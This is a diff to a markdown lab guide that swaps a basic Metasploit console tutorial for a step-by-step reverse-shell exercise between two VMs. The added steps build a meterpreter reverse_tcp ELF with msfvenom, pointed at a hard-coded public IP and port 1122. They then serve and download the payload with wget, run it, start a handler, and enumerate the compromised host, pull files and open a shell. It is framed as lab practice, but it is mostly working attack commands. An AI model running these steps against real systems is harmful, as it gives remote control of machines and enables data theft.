@@ -168,127 +168,104 @@ fi
 ### 1. Start the Console
 **Command**
 ```bash
-msfconsole
-```
-**Purpose:** Launch the Metasploit interactive console.
-**Expected Output:**
-```
-       =[ metasploit v6.4.x                          ]
-+ -- --=[ 2400+ exploits - 1200+ auxiliary - 400+ post ]
-msf6 >
+msfvenom -p linux/x64/meterpreter_reverse_tcp \
+LHOST=13.235.252.186 \
+LPORT=1122 \
+-f elf \
+-o devil.elf
 ```
  
 ---
  
-### 2. Confirm Database Connection
+### 2. Start Temporary HTTP Server on VM1
 **Command**
 ```
-db_status
-```
-**Purpose:** Verify Metasploit is connected to PostgreSQL after installation.
-**Expected Output:**
-```
-[*] Connected to msf. Connection type: postgresql.
+python3 -m http.server 8080
+
 ```
  
 ---
  
-### 3. Display Help
+### 3. Download Payload on vm2 
 **Command**
 ```
-help
+wget http://<VM1-PRIVATE-IP>:8080/devil.elf
+chmod 777 devil.elf
 ```
-**Purpose:** List all core console commands and their short descriptions.
-**Expected Output:**
-```
-Core Commands
-=============
-    Command       Description
-    -------       -----------
-    help          Help menu
-    use           Select a module
-    search        Search for modules
-    show          Show available modules or options
-```
- 
 ---
  
-### 4. Search for a Module
+### 4. Start Metasploit (VM1)
 **Command**
 ```
-search type:auxiliary scanner portscan
-```
-**Purpose:** Find modules by keyword — here, auxiliary scanner modules related to port scanning.
-**Expected Output:**
-```
-Matching Modules
-================
-   #  Name                            Rank    Description
-   0  auxiliary/scanner/portscan/tcp  normal  TCP Port Scanner
-```
- 
----
- 
-### 5. Select a Module
-**Command**
-```
-use auxiliary/scanner/portscan/tcp
-```
-**Purpose:** Load a module into the current context so its options can be viewed and configured.
-**Expected Output:**
-```
-msf6 auxiliary(scanner/portscan/tcp) >
-```
- 
----
- 
-### 6. Show Module Options
-**Command**
-```
+sudo msfconsole
+
+use exploit/multi/handler
+set payload linux/x64/meterpreter_reverse_tcp
 show options
-```
-**Purpose:** Display the settings a module needs before it can run.
-**Expected Output:**
-```
-Module options (auxiliary/scanner/portscan/tcp):
-   Name      Current Setting  Required  Description
-   RHOSTS                     yes       The target address range
-   PORTS     1-10000          yes       Ports to scan
-```
- 
----
- 
-### 7. Set a Module Option
-**Command**
-```
-set RHOSTS <VM1-Private-IP>
-```
-**Purpose:** Configure the target — your own lab VM only.
-**Expected Output:**
-```
-RHOSTS => 172.31.x.x
-```
- 
----
- 
-### 8. Show Module Info
-**Command**
-```
-info
-```
-**Purpose:** Display full details about the currently loaded module.
-**Expected Output:**
-```
-       Name: TCP Port Scanner
-     Module: auxiliary/scanner/portscan/tcp
-```
- 
----
- 
-### 9. Run the Module
-**Command**
-```
+
+set LHOST <VM1-PRIVATE-IP>
+set LPORT 1122
+
+show options
 run
+```
+
+ 
+---
+ 
+### 5. Run Payload on Target (VM2)
+**Command**
+```
+./devil.elf
+```
+ 
+---
+ 
+### 6. Meterpreter Session Enumeration
+**Command**
+```
+sysinfo
+getuid
+ifconfig
+ps
+pwd
+ls
+```
+ 
+---
+ 
+### 7. File Transfer Practice
+On VM2, create a harmless test file:
+**Command**
+```
+echo "test file for lab" > /home/ec2-user/testfile.txt
+```
+**Then, in the Meterpreter session:**
+```
+download /home/ec2-user/testfile.txt
+```
+ 
+---
+ 
+### 8. Linux Shell Practice
+**Command**
+```
+shell
+```
+```
+whoami
+hostname
+ifconfig
+uname -a
+exit
+```
+ 
+---
+ 
+### 9. Session Exit
+**Command**
+```
+exit
 ```
 **Purpose:** Execute the currently configured module.
 **Expected Output (simulated):**
